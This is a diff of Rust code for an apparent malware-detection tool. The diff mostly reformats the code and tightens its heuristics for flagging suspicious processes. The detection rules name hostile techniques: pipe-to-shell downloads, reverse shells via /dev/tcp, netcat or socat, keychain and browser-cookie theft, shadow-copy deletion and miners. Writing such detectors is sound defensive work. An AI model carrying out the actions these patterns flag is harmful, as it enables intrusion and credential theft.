@@ -104,12 +104,19 @@ pub struct Ctx {
 
 impl Ctx {
     pub fn current() -> Self {
-        Ctx { os: std::env::consts::OS, home: dirs::home_dir().map(|h| h.to_string_lossy().to_string()) }
+        Ctx {
+            os: std::env::consts::OS,
+            home: dirs::home_dir().map(|h| h.to_string_lossy().to_string()),
+        }
     }
 }
 
 fn flag(code: &'static str, severity: Severity, message: impl Into<String>) -> Flag {
-    Flag { code, severity, message: message.into() }
+    Flag {
+        code,
+        severity,
+        message: message.into(),
+    }
 }
 
 pub fn rank(s: &Severity) -> u8 {
@@ -121,15 +128,34 @@ pub fn rank(s: &Severity) -> u8 {
 }
 
 /// Lower-cased base name without `.exe`, for name comparisons on every platform.
-fn base_name(name: &str) -> String {
-    let n = name.rsplit(['/', '\\']).next().unwrap_or(name).to_lowercase();
+pub(crate) fn base_name(name: &str) -> String {
+    let n = name
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or(name)
+        .to_lowercase();
     n.strip_suffix(".exe").map(str::to_string).unwrap_or(n)
 }
 
 /// System process names and the folders their real executables live in.
 fn system_names(os: &str) -> &'static [(&'static str, &'static [&'static str])] {
-    const SYS: &[&str] = &["/system/", "/usr/libexec/", "/usr/sbin/", "/usr/bin/", "/sbin/", "/bin/"];
-    const LINUX: &[&str] = &["/usr/lib/", "/lib/", "/usr/sbin/", "/usr/bin/", "/sbin/", "/bin/", "/usr/libexec/"];
+    const SYS: &[&str] = &[
+        "/system/",
+        "/usr/libexec/",
+        "/usr/sbin/",
+        "/usr/bin/",
+        "/sbin/",
+        "/bin/",
+    ];
+    const LINUX: &[&str] = &[
+        "/usr/lib/",
+        "/lib/",
+        "/usr/sbin/",
+        "/usr/bin/",
+        "/sbin/",
+        "/bin/",
+        "/usr/libexec/",
+    ];
     const WIN32: &[&str] = &["c:\\windows\\system32\\", "c:\\windows\\syswow64\\"];
     const WIN: &[&str] = &["c:\\windows\\"];
     match os {
@@ -188,7 +214,11 @@ fn edit_distance(a: &str, b: &str) -> usize {
     for (i, ca) in a.chars().enumerate() {
         let mut cur = vec![i + 1];
         for (j, cb) in b.iter().enumerate() {
-            cur.push((prev[j] + usize::from(ca != *cb)).min(prev[j + 1] + 1).min(cur[j] + 1));
+            cur.push(
+                (prev[j] + usize::from(ca != *cb))
+                    .min(prev[j + 1] + 1)
+                    .min(cur[j] + 1),
+            );
         }
         prev = cur;
     }
@@ -197,13 +227,62 @@ fn edit_distance(a: &str, b: &str) -> usize {
 
 /// Developer tools that normally run from hidden folders in the home folder.
 const DEV_DOT_DIRS: &[&str] = &[
-    ".vscode", ".vscode-insiders", ".vscode-server", ".cursor", ".windsurf", ".cargo", ".rustup", ".npm", ".nvm", ".volta", ".fnm",
-    ".bun", ".deno", ".local", ".pyenv", ".rbenv", ".gem", ".asdf", ".sdkman", ".gradle", ".m2", ".conda", ".pixi", ".cache",
-    ".docker", ".orbstack", ".lima", ".colima", ".rd", ".kube", ".claude", ".codex", ".dotnet", ".nix-profile", ".ollama",
-    ".swiftpm", ".antigravity", ".kiro", ".zed", ".nuget", ".juliaup", ".ghcup", ".opam", ".elan", ".foundry", ".pnpm",
+    ".vscode",
+    ".vscode-insiders",
+    ".vscode-server",
+    ".cursor",
+    ".windsurf",
+    ".cargo",
+    ".rustup",
+    ".npm",
+    ".nvm",
+    ".volta",
+    ".fnm",
+    ".bun",
+    ".deno",
+    ".local",
+    ".pyenv",
+    ".rbenv",
+    ".gem",
+    ".asdf",
+    ".sdkman",
+    ".gradle",
+    ".m2",
+    ".conda",
+    ".pixi",
+    ".cache",
+    ".docker",
+    ".orbstack",
+    ".lima",
+    ".colima",
+    ".rd",
+    ".kube",
+    ".claude",
+    ".codex",
+    ".dotnet",
+    ".nix-profile",
+    ".ollama",
+    ".swiftpm",
+    ".antigravity",
+    ".kiro",
+    ".zed",
+    ".nuget",
+    ".juliaup",
+    ".ghcup",
+    ".opam",
+    ".elan",
+    ".foundry",
+    ".pnpm",
 ];
 
-const TEMP_DIRS: &[&str] = &["/tmp/", "/private/tmp/", "/var/tmp/", "/private/var/tmp/", "/dev/shm/", "/run/user/"];
+const TEMP_DIRS: &[&str] = &[
+    "/tmp/",
+    "/private/tmp/",
+    "/var/tmp/",
+    "/private/var/tmp/",
+    "/dev/shm/",
+    "/run/user/",
+];
 
 /// Where an executable lives, when that's unusual: temp/download folders, hidden folders.
 fn location_flags(exe: &str, ctx: &Ctx, out: &mut Vec<Flag>) {
@@ -212,111 +291,327 @@ fn location_flags(exe: &str, ctx: &Ctx, out: &mut Vec<Flag>) {
     let in_home = home.as_deref().is_some_and(|h| lower.starts_with(h));
 
     if ctx.os == "windows" {
-        if ["\\appdata\\local\\temp\\", "\\windows\\temp\\", "\\users\\public\\", "\\$recycle.bin\\"].iter().any(|d| lower.contains(d)) {
-            out.push(flag("temp-folder", Severity::High, "Runs from a temporary or public folder, where malware drops its programs"));
+        if [
+            "\\appdata\\local\\temp\\",
+            "\\windows\\temp\\",
+            "\\users\\public\\",
+            "\\$recycle.bin\\",
+        ]
+        .iter()
+        .any(|d| lower.contains(d))
+        {
+            out.push(flag(
+                "temp-folder",
+                Severity::High,
+                "Runs from a temporary or public folder, where malware drops its programs",
+            ));
         } else if lower.contains("\\downloads\\") {
-            out.push(flag("downloads-folder", Severity::Medium, "Runs straight from the Downloads folder"));
+            out.push(flag(
+                "downloads-folder",
+                Severity::Medium,
+                "Runs straight from the Downloads folder",
+            ));
         }
-    } else if TEMP_DIRS.iter().any(|d| lower.starts_with(d)) || (lower.starts_with("/private/var/folders/") && lower.contains("/t/")) {
-        out.push(flag("temp-folder", Severity::High, "Runs from a temporary folder, where malware drops its programs"));
+    } else if TEMP_DIRS.iter().any(|d| lower.starts_with(d))
+        || (lower.starts_with("/private/var/folders/") && lower.contains("/t/"))
+    {
+        out.push(flag(
+            "temp-folder",
+            Severity::High,
+            "Runs from a temporary folder, where malware drops its programs",
+        ));
     } else if lower.contains("/apptranslocation/") {
         out.push(flag("translocated", Severity::Info, "A downloaded app run without moving it to Applications (macOS runs it from a random folder)"));
     } else if in_home && lower.contains("/downloads/") {
-        out.push(flag("downloads-folder", Severity::Medium, "Runs straight from the Downloads folder"));
+        out.push(flag(
+            "downloads-folder",
+            Severity::Medium,
+            "Runs straight from the Downloads folder",
+        ));
     } else if in_home && lower.contains("/library/caches/") {
-        out.push(flag("cache-folder", Severity::Medium, "Runs from a cache folder, an unusual place for a program"));
+        out.push(flag(
+            "cache-folder",
+            Severity::Medium,
+            "Runs from a cache folder, an unusual place for a program",
+        ));
     }
 
     // Hidden: a file name starting with a dot, or a dot-folder that isn't a known developer tool.
     let file = exe.rsplit(['/', '\\']).next().unwrap_or(exe);
     if file.starts_with('.') && file.len() > 1 {
-        out.push(flag("hidden-file", Severity::High, "The program file is hidden (its name starts with a dot)"));
+        out.push(flag(
+            "hidden-file",
+            Severity::High,
+            "The program file is hidden (its name starts with a dot)",
+        ));
     } else if in_home {
         let rest = &exe[ctx.home.as_deref().unwrap_or("").len()..];
-        if let Some(dir) = rest.split(['/', '\\']).find(|c| c.starts_with('.') && c.len() > 1) {
+        if let Some(dir) = rest
+            .split(['/', '\\'])
+            .find(|c| c.starts_with('.') && c.len() > 1)
+        {
             if !DEV_DOT_DIRS.contains(&dir.to_lowercase().as_str()) {
-                out.push(flag("hidden-folder", Severity::Medium, format!("Runs from the hidden folder ~/{dir}")));
+                out.push(flag(
+                    "hidden-folder",
+                    Severity::Medium,
+                    format!("Runs from the hidden folder ~/{dir}"),
+                ));
             }
         }
     }
 }
 
 const SHELLS: &[&str] = &[
-    "sh", "bash", "zsh", "dash", "fish", "ksh", "csh", "tcsh", "python", "python3", "perl", "ruby", "osascript", "curl", "wget",
-    "powershell", "pwsh", "cmd", "wscript", "cscript", "mshta", "rundll32", "regsvr32",
+    "sh",
+    "bash",
+    "zsh",
+    "dash",
+    "fish",
+    "ksh",
+    "csh",
+    "tcsh",
+    "python",
+    "python3",
+    "perl",
+    "ruby",
+    "osascript",
+    "curl",
+    "wget",
+    "powershell",
+    "pwsh",
+    "cmd",
+    "wscript",
+    "cscript",
+    "mshta",
+    "rundll32",
+    "regsvr32",
 ];
 
 /// Apps that open untrusted documents and pages: a shell under them is how many attacks start.
-fn is_document_app(name: &str) -> bool {
+pub(crate) fn is_document_app(name: &str) -> bool {
     let n = base_name(name);
     const APPS: &[&str] = &[
-        "safari", "google chrome", "chrome", "firefox", "microsoft edge", "msedge", "brave browser", "brave", "arc", "opera", "vivaldi",
-        "microsoft word", "microsoft excel", "microsoft powerpoint", "microsoft outlook", "winword", "excel", "powerpnt", "outlook",
-        "mail", "messages", "preview", "acrobat", "acrord32", "adobe acrobat", "adobe acrobat reader", "thunderbird", "pages", "numbers",
-        "keynote", "libreoffice", "soffice",
+        "safari",
+        "google chrome",
+        "chrome",
+        "firefox",
+        "microsoft edge",
+        "msedge",
+        "brave browser",
+        "brave",
+        "arc",
+        "opera",
+        "vivaldi",
+        "microsoft word",
+        "microsoft excel",
+        "microsoft powerpoint",
+        "microsoft outlook",
+        "winword",
+        "excel",
+        "powerpnt",
+        "outlook",
+        "mail",
+        "messages",
+        "preview",
+        "acrobat",
+        "acrord32",
+        "adobe acrobat",
+        "adobe acrobat reader",
+        "thunderbird",
+        "pages",
+        "numbers",
+        "keynote",
+        "libreoffice",
+        "soffice",
     ];
-    APPS.contains(&n.as_str()) || n.starts_with("google chrome helper") || n.starts_with("microsoft edge helper") || n.starts_with("brave browser helper")
+    APPS.contains(&n.as_str())
+        || n.starts_with("google chrome helper")
+        || n.starts_with("microsoft edge helper")
+        || n.starts_with("brave browser helper")
 }
 
-fn is_shell(name: &str) -> bool {
+pub(crate) fn is_shell(name: &str) -> bool {
     let n = base_name(name);
-    SHELLS.contains(&n.as_str()) || (n.starts_with("python3.") && n[8..].chars().all(|c| c.is_ascii_digit()))
+    SHELLS.contains(&n.as_str())
+        || (n.starts_with("python3.") && n[8..].chars().all(|c| c.is_ascii_digit()))
 }
 
-const MINERS: &[&str] = &["xmrig", "xmr-stak", "minerd", "cpuminer", "nbminer", "t-rex", "lolminer", "ethminer", "phoenixminer", "nanominer", "gminer", "teamredminer", "srbminer"];
+const MINERS: &[&str] = &[
+    "xmrig",
+    "xmr-stak",
+    "minerd",
+    "cpuminer",
+    "nbminer",
+    "t-rex",
+    "lolminer",
+    "ethminer",
+    "phoenixminer",
+    "nanominer",
+    "gminer",
+    "teamredminer",
+    "srbminer",
+];
 
 /// Command lines that download-and-run, open a reverse shell, steal credentials or turn off protections.
 fn command_flags(cmd: &str, out: &mut Vec<Flag>) {
     let c = cmd.to_lowercase();
-    let pipes_to_shell = ["| sh", "|sh", "| bash", "|bash", "| zsh", "|zsh", "| python", "|python", "| perl", "|perl"].iter().any(|p| c.contains(p));
+    // Piped into a shell or interpreter: the first word after a `|` (not `||`) is one. Substrings
+    // aren't enough: `rg 'a|shell'` or `jq .x | base64 -d | rg y` only search text.
+    let pipes_to_shell = c.replace("||", "\u{0}").split('|').skip(1).any(|seg| {
+        let mut words = seg.split_whitespace().map(|w| w.trim_matches(|ch| "\"'`(".contains(ch)));
+        let mut first = words.next().unwrap_or("");
+        while matches!(first, "sudo" | "env" | "exec" | "nohup" | "command") || first.contains('=') {
+            first = words.next().unwrap_or("");
+        }
+        let name = first.rsplit(['/', '\\']).next().unwrap_or(first);
+        matches!(name, "sh" | "bash" | "zsh" | "dash" | "ksh" | "fish" | "python" | "python2" | "python3" | "perl" | "ruby" | "node" | "php" | "osascript" | "powershell" | "pwsh" | "iex")
+            || (name.starts_with("python3.") && name[8..].chars().all(|ch| ch.is_ascii_digit()))
+    });
+    // `sh -c "$(curl …)"`, `bash <(curl …)`: fetched and run without a pipe.
+    let runs_fetched = ["$(curl", "$(wget", "`curl", "`wget", "<(curl", "<(wget"].iter().any(|p| c.contains(p));
+    let eval_word = c.split(|ch: char| !ch.is_ascii_alphanumeric() && ch != '-').any(|w| w == "eval");
     let has = |s: &str| c.contains(s);
+    // netcat as a command of its own, not "nc " inside another word ("inc and", "sync ").
+    let netcat = c
+        .split(|ch: char| ch.is_whitespace() || ";|&()'\"`".contains(ch))
+        .any(|w| matches!(w.rsplit(['/', '\\']).next().unwrap_or(w), "nc" | "ncat" | "netcat" | "nc.exe" | "ncat.exe"));
 
-    if (has("curl ") || has("wget ")) && pipes_to_shell {
-        out.push(flag("download-and-run", Severity::High, "Downloads a script and runs it in one command"));
+    if (has("curl ") || has("wget ")) && (pipes_to_shell || runs_fetched) {
+        out.push(flag(
+            "download-and-run",
+            Severity::High,
+            "Downloads a script and runs it in one command",
+        ));
     }
-    if has("base64") && (has(" -d") || has("--decode") || has(" -D")) && (pipes_to_shell || has("eval") || has("exec")) {
-        out.push(flag("encoded-script", Severity::High, "Decodes a hidden (base64) script and runs it"));
-    }
-    if has("/dev/tcp/") || has("/dev/udp/") || (has("bash -i") && has(">&")) || has("mkfifo") && (has("nc ") || has("/bin/sh"))
-        || ((has("nc ") || has("ncat ") || has("netcat ")) && (has(" -e ") || has(" -c "))) || (has("socat") && has("exec:"))
-        || ((has("python") || has("perl") || has("ruby") || has("php")) && has("socket") && (has("pty") || has("subprocess") || has("/bin/sh") || has("exec")))
+    if has("base64")
+        && (has(" -d") || has("--decode"))
+        && (pipes_to_shell || eval_word)
     {
-        out.push(flag("reverse-shell", Severity::High, "Looks like a reverse shell: hands a command prompt to a remote machine"));
+        out.push(flag(
+            "encoded-script",
+            Severity::High,
+            "Decodes a hidden (base64) script and runs it",
+        ));
+    }
+    if has("/dev/tcp/")
+        || has("/dev/udp/")
+        || (has("bash -i") && has(">&"))
+        || has("mkfifo") && (netcat || has("/bin/sh"))
+        || (netcat && (has(" -e ") || has(" -c ")))
+        || (has("socat") && has("exec:"))
+        || ((has("python") || has("perl") || has("ruby") || has("php"))
+            && has("socket")
+            && (has("pty") || has("subprocess") || has("/bin/sh") || has("exec")))
+    {
+        out.push(flag(
+            "reverse-shell",
+            Severity::High,
+            "Looks like a reverse shell: hands a command prompt to a remote machine",
+        ));
     }
     if has("osascript") && (has("display dialog") && (has("password") || has("hidden answer"))) {
-        out.push(flag("password-prompt", Severity::High, "Shows a fake dialog asking for a password (common in Mac password stealers)"));
+        out.push(flag(
+            "password-prompt",
+            Severity::High,
+            "Shows a fake dialog asking for a password (common in Mac password stealers)",
+        ));
     }
-    if has("security ") && (has("dump-keychain") || has("find-generic-password") || has("find-internet-password")) {
-        out.push(flag("keychain-access", Severity::High, "Reads saved passwords from the keychain"));
+    if has("security ")
+        && (has("dump-keychain") || has("find-generic-password") || has("find-internet-password"))
+    {
+        out.push(flag(
+            "keychain-access",
+            Severity::High,
+            "Reads saved passwords from the keychain",
+        ));
     }
-    if has("sqlite3") && (has("cookies") || has("login data") || has("logins.json") || has("web data")) {
-        out.push(flag("browser-data", Severity::High, "Reads a browser's cookies or saved passwords"));
+    if has("sqlite3")
+        && (has("cookies") || has("login data") || has("logins.json") || has("web data"))
+    {
+        out.push(flag(
+            "browser-data",
+            Severity::High,
+            "Reads a browser's cookies or saved passwords",
+        ));
     }
-    if has("xattr") && has("com.apple.quarantine") && (has(" -d") || has(" -r")) || has("spctl --master-disable") || has("spctl --global-disable") {
-        out.push(flag("disables-protection", Severity::Medium, "Turns off macOS download protection (quarantine / Gatekeeper)"));
+    if has("xattr") && has("com.apple.quarantine") && (has(" -d") || has(" -r"))
+        || has("spctl --master-disable")
+        || has("spctl --global-disable")
+    {
+        out.push(flag(
+            "disables-protection",
+            Severity::Medium,
+            "Turns off macOS download protection (quarantine / Gatekeeper)",
+        ));
     }
-    if (has("powershell") || has("pwsh")) && (has(" -enc ") || has(" -e ") && has("==") || has("-encodedcommand") || has("frombase64string")) {
-        out.push(flag("encoded-script", Severity::High, "Runs an encoded (hidden) PowerShell script"));
+    if (has("powershell") || has("pwsh"))
+        && (has(" -enc ")
+            || has(" -e ") && has("==")
+            || has("-encodedcommand")
+            || has("frombase64string"))
+    {
+        out.push(flag(
+            "encoded-script",
+            Severity::High,
+            "Runs an encoded (hidden) PowerShell script",
+        ));
     }
-    if (has("iex") || has("invoke-expression")) && (has("downloadstring") || has("invoke-webrequest") || has("iwr ") || has("net.webclient")) {
-        out.push(flag("download-and-run", Severity::High, "Downloads a PowerShell script and runs it in memory"));
+    if (has("iex") || has("invoke-expression"))
+        && (has("downloadstring")
+            || has("invoke-webrequest")
+            || has("iwr ")
+            || has("net.webclient"))
+    {
+        out.push(flag(
+            "download-and-run",
+            Severity::High,
+            "Downloads a PowerShell script and runs it in memory",
+        ));
     }
     if (has("powershell") || has("pwsh")) && has("-windowstyle hidden") {
-        out.push(flag("hidden-window", Severity::Medium, "Runs PowerShell in a hidden window"));
+        out.push(flag(
+            "hidden-window",
+            Severity::Medium,
+            "Runs PowerShell in a hidden window",
+        ));
     }
-    if has("vssadmin") && has("delete shadows") || has("wmic shadowcopy delete") || has("bcdedit") && has("recoveryenabled no") {
-        out.push(flag("ransomware-prep", Severity::High, "Deletes backups or recovery options (a step ransomware takes before encrypting)"));
+    if has("vssadmin") && has("delete shadows")
+        || has("wmic shadowcopy delete")
+        || has("bcdedit") && has("recoveryenabled no")
+    {
+        out.push(flag(
+            "ransomware-prep",
+            Severity::High,
+            "Deletes backups or recovery options (a step ransomware takes before encrypting)",
+        ));
     }
     if has("stratum+tcp://") || has("stratum+ssl://") || has("--donate-level") {
-        out.push(flag("miner", Severity::High, "Connects to a cryptocurrency mining pool"));
+        out.push(flag(
+            "miner",
+            Severity::High,
+            "Connects to a cryptocurrency mining pool",
+        ));
     }
 }
 
 fn is_system_location(exe: &str, os: &str) -> bool {
     let l = exe.to_lowercase();
     match os {
-        "macos" => ["/system/", "/usr/", "/bin/", "/sbin/", "/library/apple/"].iter().any(|p| l.starts_with(p)),
-        "linux" => ["/usr/", "/bin/", "/sbin/", "/lib/", "/lib64/", "/opt/", "/snap/", "/nix/store/"].iter().any(|p| l.starts_with(p)),
+        "macos" => ["/system/", "/usr/", "/bin/", "/sbin/", "/library/apple/"]
+            .iter()
+            .any(|p| l.starts_with(p)),
+        "linux" => [
+            "/usr/",
+            "/bin/",
+            "/sbin/",
+            "/lib/",
+            "/lib64/",
+            "/opt/",
+            "/snap/",
+            "/nix/store/",
+        ]
+        .iter()
+        .any(|p| l.starts_with(p)),
         "windows" => l.starts_with("c:\\windows\\") || l.starts_with("c:\\program files"),
         _ => false,
     }
@@ -333,8 +628,14 @@ pub fn assess(p: &ProcInfo, parent: Option<&ProcInfo>, ctx: &Ctx) -> Vec<Flag> {
 
         if p.exe_deleted {
             if risky_place {
-                out.push(flag("deleted-executable", Severity::High, "Its program file was deleted after it started, a common way to hide malware"));
-            } else if !is_system_location(exe, ctx.os) && ctx.home.as_deref().is_some_and(|h| exe.starts_with(h)) {
+                out.push(flag(
+                    "deleted-executable",
+                    Severity::High,
+                    "Its program file was deleted after it started, a common way to hide malware",
+                ));
+            } else if !is_system_location(exe, ctx.os)
+                && ctx.home.as_deref().is_some_and(|h| exe.starts_with(h))
+            {
                 out.push(flag("deleted-executable", Severity::Medium, "Its program file was deleted or rebuilt after it started. Normal if you just rebuilt or updated it; malware also deletes itself to hide"));
             } else {
                 out.push(flag("deleted-executable", Severity::Info, "Running an older copy whose file was replaced, usually by an update. Restart it to use the new version"));
@@ -345,38 +646,84 @@ pub fn assess(p: &ProcInfo, parent: Option<&ProcInfo>, ctx: &Ctx) -> Vec<Flag> {
         // their own copies of system daemons from a runtime root that mirrors the system layout.
         let exe_lower = exe.to_lowercase();
         let exe_lower = match exe_lower.split_once("/runtimeroot/") {
-            Some((root, rest)) if root.starts_with("/library/developer/coresimulator/") || root.starts_with("/applications/xcode") => format!("/{rest}"),
+            Some((root, rest))
+                if root.starts_with("/library/developer/coresimulator/")
+                    || root.starts_with("/applications/xcode") =>
+            {
+                format!("/{rest}")
+            }
             _ => exe_lower,
         };
         let exe_base = base_name(exe);
         for (sys, dirs) in system_names(ctx.os) {
             let matches_name = name == *sys || exe_base == *sys;
             if matches_name && !dirs.iter().any(|d| exe_lower.starts_with(d)) {
-                out.push(flag("masquerading", Severity::High, format!("Named like the system process \"{sys}\" but runs from {exe}")));
+                out.push(flag(
+                    "masquerading",
+                    Severity::High,
+                    format!("Named like the system process \"{sys}\" but runs from {exe}"),
+                ));
                 break;
             }
-            if sys.len() >= 5 && !matches_name && (edit_distance(&exe_base, sys) == 1 || edit_distance(&name, sys) == 1) && !is_system_location(exe, ctx.os) {
-                out.push(flag("look-alike-name", Severity::High, format!("Its name looks like the system process \"{sys}\" with one letter changed")));
+            if sys.len() >= 5
+                && !matches_name
+                && (edit_distance(&exe_base, sys) == 1 || edit_distance(&name, sys) == 1)
+                && !is_system_location(exe, ctx.os)
+            {
+                out.push(flag(
+                    "look-alike-name",
+                    Severity::High,
+                    format!(
+                        "Its name looks like the system process \"{sys}\" with one letter changed"
+                    ),
+                ));
                 break;
             }
         }
 
         // Linux: a user program pretending to be a kernel thread ("[kworker/0:1]").
         if ctx.os == "linux" && (p.cmd.starts_with('[') && p.cmd.trim_end().ends_with(']')) {
-            out.push(flag("fake-kernel-thread", Severity::High, "Disguised as a kernel thread, but it's a normal program"));
+            out.push(flag(
+                "fake-kernel-thread",
+                Severity::High,
+                "Disguised as a kernel thread, but it's a normal program",
+            ));
         }
 
-        if p.uid == Some(0) && ctx.os != "windows" && (risky_place || ctx.home.as_deref().is_some_and(|h| exe.starts_with(h)) || exe.starts_with("/Users/") || exe.starts_with("/home/")) {
-            out.push(flag("root-from-user-folder", Severity::High, "Runs as root (full control of the computer) from a user or temporary folder"));
+        if p.uid == Some(0)
+            && ctx.os != "windows"
+            && (risky_place
+                || ctx.home.as_deref().is_some_and(|h| exe.starts_with(h))
+                || exe.starts_with("/Users/")
+                || exe.starts_with("/home/"))
+        {
+            out.push(flag(
+                "root-from-user-folder",
+                Severity::High,
+                "Runs as root (full control of the computer) from a user or temporary folder",
+            ));
         }
     }
 
     for (var, value) in &p.injection_env {
-        let tooling = value.contains("/Applications/Xcode") || value.starts_with("/usr/lib/") || value.contains("/Library/Developer/");
+        let tooling = value.contains("/Applications/Xcode")
+            || value.starts_with("/usr/lib/")
+            || value.contains("/Library/Developer/");
         out.push(flag(
             "library-injection",
-            if tooling { Severity::Info } else { Severity::High },
-            format!("{var} loads {value} into it{}", if tooling { " (developer tools do this while debugging)" } else { ", a way to spy on or change a program" }),
+            if tooling {
+                Severity::Info
+            } else {
+                Severity::High
+            },
+            format!(
+                "{var} loads {value} into it{}",
+                if tooling {
+                    " (developer tools do this while debugging)"
+                } else {
+                    ", a way to spy on or change a program"
+                }
+            ),
         ));
     }
 
@@ -389,9 +736,20 @@ pub fn assess(p: &ProcInfo, parent: Option<&ProcInfo>, ctx: &Ctx) -> Vec<Flag> {
     command_flags(&p.cmd, &mut out);
 
     if MINERS.iter().any(|m| name.contains(m)) {
-        out.push(flag("miner", Severity::High, "Named like a cryptocurrency miner"));
+        out.push(flag(
+            "miner",
+            Severity::High,
+            "Named like a cryptocurrency miner",
+        ));
     } else if p.cpu >= 80.0 && out.iter().any(|f| f.severity != Severity::Info) {
-        out.push(flag("high-cpu", Severity::Medium, format!("Uses {:.0}% of a CPU core while also looking suspicious (miners do this)", p.cpu)));
+        out.push(flag(
+            "high-cpu",
+            Severity::Medium,
+            format!(
+                "Uses {:.0}% of a CPU core while also looking suspicious (miners do this)",
+                p.cpu
+            ),
+        ));
     }
 
     // One flag per code, the worst kept.
@@ -422,17 +780,37 @@ struct Listing {
 fn cross_view(sys_pids: &HashSet<u32>) -> (Vec<ProcessView>, Vec<HiddenProcess>) {
     let first = listings(sys_pids);
     let probed = probe_all();
-    let mut views: Vec<ProcessView> = first.iter().map(|l| ProcessView { name: l.name.clone(), detail: l.detail.clone(), count: l.pids.len() }).collect();
-    views.push(ProcessView { name: "Direct probe".into(), detail: probe_detail().into(), count: probed.len() });
+    let mut views: Vec<ProcessView> = first
+        .iter()
+        .map(|l| ProcessView {
+            name: l.name.clone(),
+            detail: l.detail.clone(),
+            count: l.pids.len(),
+        })
+        .collect();
+    views.push(ProcessView {
+        name: "Direct probe".into(),
+        detail: probe_detail().into(),
+        count: probed.len(),
+    });
     if first.is_empty() {
         return (views, Vec::new());
     }
 
-    let suspects = |lists: &[Listing], candidates: &mut dyn Iterator<Item = u32>| -> Vec<(u32, Vec<String>, Vec<String>)> {
+    let suspects = |lists: &[Listing],
+                    candidates: &mut dyn Iterator<Item = u32>|
+     -> Vec<(u32, Vec<String>, Vec<String>)> {
         candidates
             .filter_map(|pid| {
-                let (seen, missing): (Vec<&Listing>, Vec<&Listing>) = lists.iter().partition(|l| l.pids.contains(&pid));
-                (!missing.is_empty()).then(|| (pid, seen.iter().map(|l| l.name.clone()).collect(), missing.iter().map(|l| l.name.clone()).collect()))
+                let (seen, missing): (Vec<&Listing>, Vec<&Listing>) =
+                    lists.iter().partition(|l| l.pids.contains(&pid));
+                (!missing.is_empty()).then(|| {
+                    (
+                        pid,
+                        seen.iter().map(|l| l.name.clone()).collect(),
+                        missing.iter().map(|l| l.name.clone()).collect(),
+                    )
+                })
             })
             .collect()
     };
@@ -447,14 +825,28 @@ fn cross_view(sys_pids: &HashSet<u32>) -> (Vec<ProcessView>, Vec<HiddenProcess>)
     sys.refresh_processes(ProcessesToUpdate::All, true);
     let second = listings(&sys.processes().keys().map(|p| p.as_u32()).collect());
     let zombies = zombie_pids();
-    let round2: HashMap<u32, (Vec<String>, Vec<String>)> =
-        suspects(&second, &mut round1.iter().map(|s| s.0).filter(|pid| probe(*pid) && !zombies.contains(pid))).into_iter().map(|(p, s, m)| (p, (s, m))).collect();
+    let round2: HashMap<u32, (Vec<String>, Vec<String>)> = suspects(
+        &second,
+        &mut round1
+            .iter()
+            .map(|s| s.0)
+            .filter(|pid| probe(*pid) && !zombies.contains(pid)),
+    )
+    .into_iter()
+    .map(|(p, s, m)| (p, (s, m)))
+    .collect();
 
     let mut hidden = Vec::new();
     for (pid, _, missing1) in round1 {
-        let Some((seen, missing2)) = round2.get(&pid) else { continue };
+        let Some((seen, missing2)) = round2.get(&pid) else {
+            continue;
+        };
         // Missing from the same listing both times.
-        let missing: Vec<String> = missing2.iter().filter(|m| missing1.contains(m)).cloned().collect();
+        let missing: Vec<String> = missing2
+            .iter()
+            .filter(|m| missing1.contains(m))
+            .cloned()
+            .collect();
         if missing.is_empty() {
             continue;
         }
@@ -478,9 +870,20 @@ fn cross_view(sys_pids: &HashSet<u32>) -> (Vec<ProcessView>, Vec<HiddenProcess>)
 }
 
 fn ps_listing() -> Option<Listing> {
-    let out = run_quiet("ps", &if std::env::consts::OS == "macos" { vec!["-axo", "pid="] } else { vec!["-eo", "pid="] })?;
+    let out = run_quiet(
+        "ps",
+        &if std::env::consts::OS == "macos" {
+            vec!["-axo", "pid="]
+        } else {
+            vec!["-eo", "pid="]
+        },
+    )?;
     let pids: HashSet<u32> = out.lines().filter_map(|l| l.trim().parse().ok()).collect();
-    (!pids.is_empty()).then(|| Listing { name: "ps".into(), detail: "the ps command".into(), pids })
+    (!pids.is_empty()).then(|| Listing {
+        name: "ps".into(),
+        detail: "the ps command".into(),
+        pids,
+    })
 }
 
 /// Zombies (exited, waiting for their parent) show in some views and not others; they aren't hidden.
@@ -488,7 +891,11 @@ fn zombie_pids() -> HashSet<u32> {
     if std::env::consts::OS == "windows" {
         return HashSet::new();
     }
-    let args: &[&str] = if std::env::consts::OS == "macos" { &["-axo", "pid=,stat="] } else { &["-eo", "pid=,stat="] };
+    let args: &[&str] = if std::env::consts::OS == "macos" {
+        &["-axo", "pid=,stat="]
+    } else {
+        &["-eo", "pid=,stat="]
+    };
     run_quiet("ps", args)
         .map(|out| {
             out.lines()
@@ -504,14 +911,18 @@ fn zombie_pids() -> HashSet<u32> {
 
 fn run_quiet(program: &str, args: &[&str]) -> Option<String> {
     let mut cmd = std::process::Command::new(program);
-    cmd.args(args).stdin(std::process::Stdio::null()).stderr(std::process::Stdio::null());
+    cmd.args(args)
+        .stdin(std::process::Stdio::null())
+        .stderr(std::process::Stdio::null());
     #[cfg(windows)]
     {
         use std::os::windows::process::CommandExt;
         cmd.creation_flags(0x0800_0000); // CREATE_NO_WINDOW
     }
     let out = cmd.output().ok()?;
-    out.status.success().then(|| String::from_utf8_lossy(&out.stdout).to_string())
+    out.status
+        .success()
+        .then(|| String::from_utf8_lossy(&out.stdout).to_string())
 }
 
 fn listings(sys_pids: &HashSet<u32>) -> Vec<Listing> {
@@ -522,7 +933,11 @@ fn listings(sys_pids: &HashSet<u32>) -> Vec<Listing> {
         "windows" => "NtQuerySystemInformation",
         _ => "system list",
     };
-    v.push(Listing { name: "System list".into(), detail: sys_detail.into(), pids: sys_pids.clone() });
+    v.push(Listing {
+        name: "System list".into(),
+        detail: sys_detail.into(),
+        pids: sys_pids.clone(),
+    });
     if std::env::consts::OS != "windows" {
         v.extend(ps_listing());
     }
@@ -555,7 +970,10 @@ mod platform {
 
     pub fn probe_range() -> std::ops::RangeInclusive<u32> {
         if std::env::consts::OS == "linux" {
-            let max = std::fs::read_to_string("/proc/sys/kernel/pid_max").ok().and_then(|s| s.trim().parse().ok()).unwrap_or(4_194_304u32);
+            let max = std::fs::read_to_string("/proc/sys/kernel/pid_max")
+                .ok()
+                .and_then(|s| s.trim().parse().ok())
+                .unwrap_or(4_194_304u32);
             1..=max.min(4_194_304)
         } else {
             1..=99_999 // macOS PID_MAX
@@ -586,13 +1004,21 @@ mod platform {
 
     pub fn describe(pid: u32) -> (Option<String>, Option<String>) {
         if std::env::consts::OS == "linux" {
